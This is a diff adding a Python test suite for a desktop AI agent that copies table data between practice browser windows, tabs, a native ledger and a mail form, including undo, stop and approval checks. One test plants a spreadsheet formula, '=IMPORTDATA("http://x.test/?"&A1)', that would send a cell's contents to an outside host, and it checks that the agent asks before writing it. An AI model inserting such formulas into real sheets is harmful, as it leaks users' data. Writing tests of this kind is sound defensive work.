@@ -1,0 +1,225 @@
+"""Work that spans windows: reading one while acting in another, whole columns from table to table, two tabs side by side. Practice windows only.
+
+    python lab/aside.py lab/across_test.py                    without a model: what is read, what is written, what is refused
+    python lab/aside.py lab/across_test.py claude [names]     goals in plain words, scored from what the pages themselves hold
+    python lab/aside.py lab/across_test.py before [names]     the same goals without across.py
+"""
+from here import LAB, ROOT, SCRATCH
+import json, os, subprocess, sys, threading, time
+from pathlib import Path
+from types import SimpleNamespace as Fake
+sys.path[:0] = [ROOT, LAB]; sys.stdout.reconfigure(encoding="utf-8")
+import lab_chrome as lc, native, page, pc, undo
+from hands import Hands; from desk import Desk; from desktop import Desktop; from pilot import TerpPilot, SYSTEM, DESK
+HERE = (Path(__file__).parent / "across.html").as_uri(); good, u = [], native.u
+
+
+def check(name, ok, seen=""):
+    good.append(bool(ok)); print("PASS" if ok else "FAIL", name, "" if ok else f"| {seen!r}"[:700], flush=True)
+
+
+def refuses(says, f):
+    try: f()
+    except (pc.Trouble, undo.Gone) as e: return says in str(e) or print("   it said:", e)
+    print("   it did not refuse")
+
+
+class Script:
+    """A brain that writes what the test tells it to, and keeps what it was asked."""
+    short, slow, cut = True, False, 0
+    def __init__(self): self.asked, self.next = [], []
+    def ask(self, prompt, on_text=None, picture=None):
+        self.asked.append(prompt); step = self.next.pop(0); on_text((step(prompt) if callable(step) else step) + "\n")
+    def drop(self): return True
+
+
+class Room:
+    """The practice windows: orders, a sheet, a mail and a shop with two tabs in one Chrome, and a native ledger."""
+    def __init__(self, plain=False):
+        self.h = Hands("across"); self.h.call("set_agent_cursor_enabled", enabled=False); self.w = {}
+        self.p, self.w["orders"] = lc.start(self.h, HERE + "#orders")
+        self.d = d = Desktop(self.h, only={self.p.pid}); d.watching = False; self.brought = []
+        for name in ("cells", "inputs", "mail", "lens"): self.w[name] = self.window(HERE + "#" + name)
+        self.js("lens", f"window.open({HERE + '#lens2'!r}, '_blank'); 1", gesture=True); self.js("orders", f"window.open({HERE + '#cells2'!r}, '_blank'); 1", gesture=True); time.sleep(.6)
+        self.desk = Desk("ledger", "ledger.ps1"); d.only.add(self.desk.pid); time.sleep(.5)
+        self.w["ledger"] = next(x["window_id"] for x in d.windows() if x["pid"] == self.desk.pid)
+        self.first("lens"); self.first("orders")
+        front = d.front_of; d.front_of = lambda x: (self.brought.append(x["title"]), setattr(d, "front", x["window_id"]), d.at(x))[2]
+        self.brain, self.asked = Script(), []
+        self.L = TerpPilot(self.h, self.brain, lambda what, chosen="": (self.asked.append(what), self.yes)[1], lambda k, **f: k in ("repair", "note") and print("      ", k, str(f)[:300]))
+        self.L.services, self.yes = dict(pc=lambda s, w: None), False
+        if not plain:
+            from across import Across
+            self.host = Fake(terppilot=self.L, desktop=d, hands=self.h, approve=lambda what, chosen: self.L.approve(what, chosen), quick=lambda t, w: None, system=Fake(selected=lambda w: "")); self.host.across = a = Across(self.host)
+            self.host.owner = lambda do: a if do in a.DO else None; self.L.host, self.a = self.host, a
+
+    def window(self, url):
+        before = {x["window_id"] for x in self.d.windows()}
+        subprocess.Popen([lc.CH, "--user-data-dir=" + lc.PROFILE, "--new-window", url], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        end = time.time() + 12
+        while time.time() < end:
+            new = [x["window_id"] for x in self.d.windows() if x["window_id"] not in before]
+            if new: time.sleep(.6); return new[0]
+            time.sleep(.1)
+        raise RuntimeError("no window for " + url)
+    def first(self, name):
+        """The first tab of that window is the one that shows."""
+        tabs = page.tabs(self.w[name])
+        if not tabs[0]["selected"]: self.d.at(self.entry(name)).click(tabs[0]); time.sleep(.5)
+    def entry(self, name): return next(x for x in self.d.windows() if x["window_id"] == self.w[name])
+    def at(self, name): self.d.front = self.w[name]; return self.d.current()
+    def n(self, name): self.d.windows(); return self.d.numbers[self.w[name]]
+    def js(self, name, code, gesture=False):
+        t = lc.Tab(next(x for x in lc.pages() if x["url"].endswith("#" + name))["webSocketDebuggerUrl"])
+        try: return t.call("Runtime.evaluate", expression=code, returnByValue=True, userGesture=gesture)["result"]["result"].get("value")
+        finally: t.close()
+    def rows(self, name): return [r for r in (self.js(name, "S.rows") if name != "ledger" else self.desk.state()["rows"])]
+    def fresh(self, *names):
+        for n in names: self.js(n, "location.reload(); 1")
+        time.sleep(1.2)
+    def say(self, goal, where, *answers, talk=()):
+        self.brain.next, self.brain.asked = list(answers), []; self.asked.clear()
+        return self.L.run(goal, self.at(where), 8, self.d, talk)
+    def numbers(self):
+        """Three order numbers without their amounts, the last one unknown to the shop."""
+        self.js("inputs", f"[3, 4, 5].forEach((r, i) => {{const b = document.querySelector(`input[data-r='${{r}}'][data-c='0']`); b.value = ['{ORDERS[20]}', '{ORDERS[3]}', 'TP-1'][i]; b.dispatchEvent(new Event('input', {{bubbles: true}}))}})")
+    def close(self): self.d.watching = False; self.desk.close(); lc.stop(); self.h.close()
+
+
+ORDERS = [f"TP-{40817 + i * 37}" for i in range(24)]; TOTALS = [f"${19.5 + i * 7.35:.2f}" for i in range(24)]
+
+
+def without_model(R):
+    a, clip, front = R.a, u.GetClipboardSequenceNumber(), u.GetForegroundWindow()
+    name = lambda prompt, where: next(l.split()[1] for l in prompt.split("\n") if l.startswith("Table") and f"in {where}:" in l)
+    J = lambda **k: json.dumps({k_.rstrip("_"): v for k_, v in k.items()})
+    only = lambda *names: setattr(R.d, "windows", lambda: [x for x in real() if x["window_id"] in [R.w[n] for n in names]]); real = R.d.windows
+    COPY = "Copy the order numbers and totals from this page into the spreadsheet"
+    # one answer: read here, written there
+    for sheet in ("cells", "inputs"):
+        only("orders", sheet); n = R.n(sheet); fill = lambda p, **more: J(do="fill", from_=name(p, "this window"), to=name(p, f"window {n}"), cols={"Order": "Order number", "Total": "Amount"}, **more)
+        r = R.say(COPY, "orders", lambda p: f'window {n}\n{fill(p)}\ndone "Copied them over."'); rows, prompt = R.rows(sheet), R.brain.asked[0]
+        check(f"{sheet}: 24 orders with totals go below what was there, in one answer ({r['total_ms']} ms)", r["status"] == "done" and r["calls"] == 1 and rows[0] == ["TP-40100", "$5.00", "yes"] and
+              [x for x in rows[1:25]] == [[o, t, ""] for o, t in zip(ORDERS, TOTALS)] and not any(map(any, rows[25:])), (r["say"], rows[:4]))
+        check(f"{sheet}: the brain saw the last order, which is scrolled out of sight", ORDERS[-1] in prompt and "Text further down" not in prompt)
+        r = R.say("undo that", sheet); check(f"{sheet}: undo empties just those cells again ({r['total_ms']} ms)", r["status"] == "done" and R.rows(sheet)[:2] == [["TP-40100", "$5.00", "yes"], ["", "", ""]] and not any(map(any, R.rows(sheet)[1:])), (r["say"], R.rows(sheet)[:3]))
+        r = R.say(COPY, "orders", lambda p: f'window {n}\n{fill(p, only=[2, 6], row=5)}\ndone "Two of them."'); rows = R.rows(sheet)
+        check(f"{sheet}: only some rows, beginning at a certain one", [x[0] for x in rows if x[0]] == ["TP-40100", ORDERS[1], ORDERS[5]] and rows[4 - (sheet == "cells")][:2] == [ORDERS[1], TOTALS[1]], rows[:8])
+        a.more(R.at(sheet).read()); t, mine = list(a.tables.values())[-1], R.at(sheet).read(); a.more(R.at("orders").read()); src = list(a.tables)[-1]; go = lambda **k: a.fill(dict(dict(from_=0, to=t.name, **{"from": src}), **k), mine)
+        before = R.rows(sheet)
+        check(f"{sheet}: a row that is taken is not written over", refuses("already has", lambda: go(cols={"Order": "Order number"}, row=2 if sheet == "cells" else 1)) and R.rows(sheet) == before)
+        check(f"{sheet}: a column that is not there is not guessed", refuses("no one column", lambda: go(cols={"Order": "Shipping"})) and refuses("no one column", lambda: go(cols={"Weight": "Amount"})) and R.rows(sheet) == before)
+        check(f"{sheet}: too little room is said before anything is written", refuses("not enough room", lambda: go(cols={"Order": "Order number"}, row=20)) and R.rows(sheet) == before)
+        R.fresh(sheet)
+    # values that belong to a number that is there already
+    R.numbers()
+    only("orders", "inputs"); n = R.n("inputs")
+    r = R.say("Look up the totals of these orders on this page and add them in the spreadsheet", "orders", lambda p: f'window {n}\n' + J(do="fill", from_=name(p, "this window"), to=name(p, f"window {n}"), cols=dict(Total="Amount"), by={"Order": "Order number"}) + '\ndone "Added them."')
+    rows = R.rows("inputs"); check("each total goes next to its own order number, and the unknown one stays empty", rows[3:6] == [[ORDERS[20], TOTALS[20], ""], [ORDERS[3], TOTALS[3], ""], ["TP-1", "", ""]] and not any(map(any, rows[6:])), rows[:7])
+    # a native table: written to, and read for a mail
+    only("ledger", "orders"); n = R.n("ledger")
+    r = R.say("Add May with 12 dollars and June with 1310.5 to the budget ledger", "orders", lambda p: f'window {n}\n' + J(do="fill", to=name(p, f"window {n}"), cols=["Month", "Amount"], rows=[["May", "$12.00"], ["June", "1310.5"]]) + '\ndone "Added."')
+    check(f"ledger: a native table grows by two rows ({r['total_ms']} ms)", [x[:2] for x in R.rows("ledger")[3:]] == [["April", "$1,077.89"], ["May", "$12.00"], ["June", "1310.5"]], (r["say"], R.rows("ledger")))
+    only("mail", "ledger"); box = lambda p: next(l for l in p.split("\n") if 'edit "Reply"' in l)[1:].split("]")[0]
+    send = lambda p: next(l for l in p.split("\n") if 'button "Send"' in l)[1:].split("]")[0]
+    ask = "Reply to this mail with the March and April figures from the ledger"
+    r = R.say(ask, "mail", lambda p: f'set {box(p)} "March was $1,310.42, April $1,077.89."\nclick {send(p)}\ndone gone "March was" "Sent."')
+    check("mail: the figures are read next to it, and sending still asks", "3: March | $1,310.42 | checked" in R.brain.asked[0] and r["status"] == "declined" and len(R.asked) == 1 and "Send" in R.asked[0] and not R.js("mail", "S.sent"), (r["say"], R.asked, R.brain.asked[0][-1500:]))
+    check("mail: the text is in the box", R.js("mail", "document.querySelector('textarea').value") == "March was $1,310.42, April $1,077.89.")
+    # two tabs
+    only("lens"); ask = "Compare these two tabs, which lens is lighter?"
+    r = R.say(ask, "lens", 'answer "The 1.8."'); p = R.brain.asked[0]; showing = next(t["label"] for t in page.tabs(R.w["lens"]) if t["selected"])
+    check(f"tabs: both are read down to the last line, and his own tab is back ({r['total_ms']} ms)", all(x in p for x in ("524 g", "190 g", "$1,199", "$449", "Lisbon", "Oslo")) and "1.4" in showing, (showing, p[-1500:]))
+    w = R.at("lens").read(); R.L.halted = False; text, near = a.beside(ask, w, still=True)
+    check("tabs: nothing moves while he may still be talking", "was not read" in text and "190 g" not in text)
+    tab = next(t["id"] for t in w.tabs if "1.8" in t["label"]); text = a.peek(dict(do="peek", tab=tab), w)
+    check("tabs: the brain can ask for a look itself", "190 g" in text and "524 g" not in text and w.title.count("1.4"))
+    # the sheet is a tab behind the page
+    only("orders"); tab = next(t["id"] for t in page.tabs(R.w["orders"]) if "Price list" in t["label"]); R.brain.next = []
+    r = R.say("Copy the order numbers into the price list", "orders", lambda p: f"tab {tab}" if f"tab {tab} of window" in p else 'fail "no word of the tab"',
+              lambda p: J(do="fill", from_=name(R.brain.asked[0], "this window"), to=name(p, "this window"), cols={"Order": "Order number"}) + '\ndone "Copied."'); rows = R.rows("cells2")
+    check(f"a sheet in a tab behind the page: what was read is kept on the way there ({r['total_ms']} ms)", r["status"] == "done" and r["calls"] == 2 and [x[0] for x in rows[1:26]] == ORDERS + [""], (r["say"], rows[:4]))
+    R.first("orders")
+    # stop, and what needs none of this
+    only("orders", "cells"); n = R.n("cells")
+    def stopped(p):
+        threading.Timer(.5, lambda: setattr(R.L, "halted", True)).start(); return f'window {n}\n' + J(do="fill", from_=name(p, "this window"), to=name(p, f"window {n}"), cols=dict(Order="Order number", Total="Amount", Customer="Checked")) + '\ndone "x"'
+    r = R.say(COPY, "orders", stopped); some = sum(map(bool, sum(R.rows("cells")[1:], []))); time.sleep(.5); then = sum(map(bool, sum(R.rows("cells")[1:], [])))
+    check(f"stop ends it in the middle of the table ({some} of 72 cells)", r["status"] == "stopped" and 0 < some < 72 and then - some <= 1, (r["status"], some, then)); R.L.halted = False
+    r = R.say("undo that", "cells"); check(f"undo takes out what went in before the stop ({r['total_ms']} ms)", r["status"] == "done" and not any(map(any, R.rows("cells")[1:])), (r["say"], R.rows("cells")[:4]))
+    # what he does himself in between, and what may not go in without him
+    R.d.windows = real
+    def pair(sheet): a.more(R.at("orders").read()); s = list(a.tables)[-1]; w = R.d.at(R.entry(sheet)).read(); a.more(w); return dict(do="fill", **{"from": s}, to=list(a.tables)[-1]), w
+    st, w = pair("cells"); a.fill(dict(st, cols={"Order": "Order number"}, only=[1, 2, 3]), w); R.js("cells", "S.rows[2][0]='HIS';document.querySelector('td[data-r=\"2\"][data-c=\"0\"]').textContent='HIS';1"); time.sleep(.3); a.empty()
+    check("undo leaves the cell that he changed himself", [x[0] for x in R.rows("cells")[1:4]] == ["", "HIS", ""], R.rows("cells")[:5]); R.fresh("cells")
+    st, w = pair("inputs"); one = dict(st, cols={"Order": "Order number"}, only=[1, 2], row=10); had = R.rows("inputs"); a.fill(one, w); a.fill(one, w)
+    check("undo of a copy that had nothing to do leaves the one before it", refuses("nothing to take out", a.empty) and R.rows("inputs")[9][0] == ORDERS[0], R.rows("inputs")[:12]); a.empty(); check("and then that one goes as well", R.rows("inputs") == had, R.rows("inputs")[:12])
+    st, w = pair("cells"); bad = '=IMPORTDATA("http://x.test/?"&A1)'; a.tables[st["from"]].cells[1, 1]["text"] = bad; R.asked.clear(); one = dict(st, cols={"Customer": "Order number"}, only=[1])
+    check("a formula out of a page is asked about, and no means no", refuses("said no", lambda: a.fill(one, w)) and len(R.asked) == 1 and bad in R.asked[0] and not any(map(any, R.rows("cells")[1:])), R.asked)
+    R.yes = True; a.fill(one, w); check("with his yes it goes in", R.rows("cells")[1][0] == bad); R.yes = False; R.asked.clear(); R.fresh("cells")
+    u.ShowWindow(native.w.HWND(R.w["cells"]), 6); time.sleep(.6); st, w = pair("cells"); a.fill(dict(st, cols={"Order": "Order number"}, only=[1, 2]), w)
+    check("a sheet in a window that was minimized is filled too", [x[0] for x in R.rows("cells")[1:4]] == ORDERS[:2] + [""], R.rows("cells")[:4]); R.fresh("cells")
+    # he goes to another tab in the middle of it: no letter may land in the page that shows then
+    R.fresh("cells2")
+    tab = next(t for t in page.tabs(R.w["orders"]) if "Price list" in t["label"]); w = R.at("orders").read(); a.more(w); src = list(a.tables)[-1]; w.click(tab); time.sleep(.6); w = R.at("orders").read(); a.more(w); sheet = list(a.tables)[-1]
+    R.js("orders", "window.T=[];for(const k of ['mousedown','keydown','keypress','input'])addEventListener(k,e=>T.push(k),true);1"); had = sum(map(bool, sum(R.rows("cells2"), [])))
+    t, went = time.perf_counter(), []; threading.Timer(.4, lambda: (R.d.at(R.entry("orders")).click(page.tabs(R.w["orders"])[0]), went.append(round(time.perf_counter() - t, 2)))).start()
+    check("he goes to another tab meanwhile: it ends there", refuses("not showing", lambda: a.fill({"do": "fill", "from": src, "to": sheet, "cols": {"Order": "Order number", "Total": "Amount", "Customer": "Checked"}}, w)), dict(went=went, over=round(time.perf_counter() - t, 2)))
+    check("and the page that shows then got one key at most, which was on its way already", R.js("orders", "T.length") <= 1 and 0 < sum(map(bool, sum(R.rows("cells2"), []))) - had < 72, (R.js("orders", "T.join()"), had, sum(map(bool, sum(R.rows("cells2"), [])))))
+    # thousands of rows
+    R.first("orders"); R.js("orders", "document.querySelector('table').innerHTML='<tr><th>Order<th>Total</tr>'+[...Array(2000)].map((_,i)=>`<tr><td>N-${i}<td>${i}`).join('');1"); time.sleep(2)
+    t = time.perf_counter(); w = R.at("orders").read(); mid = time.perf_counter(); text = a.more(w); ms = 1000 * (time.perf_counter() - mid); src = a.tables[list(a.tables)[-1]]
+    check(f"of 2000 rows only the first are read at first ({ms:.0f} ms)", src.part and "N-5 |" in text and "2000 rows" in text and len(src.cells) < 200, (text[:300], len(src.cells)))
+    w = R.at("cells").read(); a.more(w); a.fill({"from": src.name, "to": list(a.tables)[-1], "cols": {"Order": "Order number"}, "only": [1500, 2000]}, w)
+    check("and the last ones can still be copied", [x[0] for x in R.rows("cells")[1:3]] == ["N-1499", "N-1999"], R.rows("cells")[:4]); R.fresh("cells", "orders")
+    w, most = R.at("orders").read(), 0
+    for goal in ("Close the other tab", "Go to the spreadsheet", "Take me to the stock ledger", "Pull up the spreadsheet", "Scroll down a bit", "Write a post about the new ledger", "Put Chrome on the left and Discord on the right", "Refresh the orders", "What is the total of the last order?", "Copy the first order number", "Click both buttons"):
+        t = time.perf_counter(); text, near = a.beside(goal, w); ms = 1000 * (time.perf_counter() - t); most = max(most, ms)
+        if ms > 2: print(f"     {ms:.0f} ms to find that out: {goal}")
+        if text or near: check("reads nothing else for: " + goal, False, text)
+    check(f"nothing else is read for requests about one window (at most {most:.0f} ms)", most < 150, most)
+    check("no window came to the front, and nobody was asked but for the mail", not R.brought and u.GetForegroundWindow() == front, (R.brought, front, u.GetForegroundWindow()))
+    print("     the clipboard was left alone" if u.GetClipboardSequenceNumber() == clip else "     the clipboard changed meanwhile, which can be the owner of this PC")
+
+
+def goals(R, names, plain):
+    from brain import ClaudeBrain, DEFAULT
+    R.L.brain = brain = ClaudeBrain(DEFAULT, SYSTEM + DESK); brain.ask('Warm up. Reply with {"do":"look"} only.')
+    book = lambda: R.rows("cells")[1:]
+    TASKS = {
+        "orders": ("orders", "Copy the order numbers and totals from this page into the stock ledger spreadsheet", ("done",), lambda r: [x[:2] for x in book()[:24]] == [list(x) for x in zip(ORDERS, TOTALS)], "cells"),
+        "unpaid": ("orders", "Put just the unpaid orders into the stock ledger spreadsheet, number and amount", ("done",), lambda r: [x[:2] for x in book()[:7]] == [[ORDERS[i], TOTALS[i]] for i in range(1, 24, 4)] + [["", ""]], "cells"),
+        "look up": ("inputs", "Fill in the amounts for the orders in this list, you can find them on the Northwind orders page", ("done",), lambda r: [x[:2] for x in R.rows("inputs")[3:6]] == [[ORDERS[20], TOTALS[20]], [ORDERS[3], TOTALS[3]], ["TP-1", ""]], "inputs"),
+        "tab behind": ("orders", "Copy all the order numbers into the price list", ("done",), lambda r: [x[0] for x in R.rows("cells2")[1:26]] == ORDERS + [""], None),
+        "tabs": ("lens", "Compare these two tabs, which lens is lighter and what does each one cost?", ("done", "answer", "think"), lambda r: all(x in r["say"].replace(",", "") for x in ("449", "1199")) and "1.8" in r["say"], None),
+        "mail": ("mail", "Reply to this mail with the March and April amounts from the budget ledger, but don't send it yet", ("done",), lambda r: "1,310.42" in (t := R.js("mail", "document.querySelector('textarea').value")) and "1,077.89" in t and not R.js("mail", "S.sent"), "mail"),
+    }
+    for n in names or TASKS:
+        where, goal, status, right, clean = TASKS[n]; R.asked.clear(); R.brought.clear(); R.yes = n != "mail"
+        if n == "look up": R.numbers()
+        r = R.L.run(goal, R.at(where), 8, R.d, []); time.sleep(.4); ok = r["status"] in status and right(r) and not R.brought
+        check(f"{n}: {r['status']}, first {r['first_action_ms']} total {r['total_ms']} ms, {len(r['steps'])} steps, {r['calls']} calls, {r['repairs']} repairs, asked {len(R.asked)} times, to the front: {len(R.brought)} | {r['say'][:170]}", ok, [{k: v for k, v in s.items() if k != "ms"} for s in r["steps"]])
+        if clean: R.fresh(clean)
+    brain.close()
+
+
+R = Room("before" in sys.argv); code = 1
+if "time" in sys.argv:
+    import across, collections; spent = collections.Counter(); calls = collections.Counter()
+    def timed(o, n):
+        f = getattr(o, n)
+        def g(*a, **k):
+            t = time.perf_counter()
+            try: return f(*a, **k)
+            finally: spent[n] += time.perf_counter() - t; calls[n] += 1
+        setattr(o, n, g)
+    for o, n in ((across.Across, "beside"), (across.Across, "meant"), (across.Across, "more"), (across.Table, "read"), (across.Across, "write"), (across.Across, "put"), (across, "everything"), (across, "tables"), (page.Page, "tap"), (page.Page, "chord"), (page.Page, "point"), (page.Page, "once"), (page.Page, "read"), (page.Page, "choices"), (R.d, "windows"), (R.d, "describe")): timed(o, n)
+try:
+    print({k: R.n(k) for k in R.w}, [t["label"] + "*" * bool(t["selected"]) for t in page.tabs(R.w["lens"])])
+    if {"claude", "before"} & set(sys.argv): goals(R, sys.argv[2:], "before" in sys.argv)
+    else: without_model(R)
+    print(f"{sum(good)}/{len(good)}"); code = 0 if all(good) else 1
+finally:
+    if "time" in sys.argv: print({n: f"{spent[n]:.2f} s / {calls[n]}" for n in spent})
+    R.close()
+sys.stdout.flush(); os._exit(code)
